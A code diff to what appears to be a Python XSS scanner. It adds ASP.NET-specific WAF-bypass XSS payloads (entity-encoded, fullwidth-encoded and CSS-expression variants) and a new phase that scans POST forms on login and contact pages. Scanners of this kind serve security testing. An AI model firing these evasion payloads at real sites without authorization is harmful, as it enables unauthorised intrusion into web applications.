@@ -202,6 +202,11 @@ WAF_BYPASS_PAYLOADS = {
         '<img src=x onerror=[]["find"]["constructor"]("print(1)")()>',
         '<svg/onload=eval?.("print(1)")>',
     ],
+    "aspnet": [
+        '<img src=x onerror=&#x61;&#x6C;&#x65;&#x72;&#x74;(1)>',
+        '%uff1cscript%uff1e',
+        '<div style="xss:expression(alert(1))">',
+    ],
 }
 
 # ── Polyglot payloads (work in multiple contexts) ──
@@ -298,6 +303,15 @@ class XSSScanner:
             if check_dom:
                 dom_results = await self._check_dom_xss(url, session)
                 results.extend(dom_results)
+            # Phase 5: POST forms on parameterless pages (login, contact, etc.)
+            try:
+                async with session.get(url, ssl=False,
+                                       timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                    html_body = await resp.text(errors='replace')
+                form_results = await self.scan_forms(url, html_body, session, waf_name)
+                results.extend(form_results)
+            except Exception as e:
+                logger.debug(f"[XSS] Form scan error (no-param path): {e}")
             return results
 
         # Prioritize interesting params
@@ -381,6 +395,16 @@ class XSSScanner:
         # Phase 4: Blind XSS injection
         if blind_callback:
             await self._inject_blind_xss(url, params, session, blind_callback)
+
+        # Phase 5: POST-based form XSS
+        try:
+            async with session.get(url, ssl=False,
+                                   timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                html_body = await resp.text(errors='replace')
+            form_results = await self.scan_forms(url, html_body, session, waf_name)
+            results.extend(form_results)
+        except Exception as e:
+            logger.debug(f"[XSS] Form scan error: {e}")
 
         if results:
             logger.info(f"[XSS] Found {len(results)} XSS vulnerabilities on {url[:60]}")
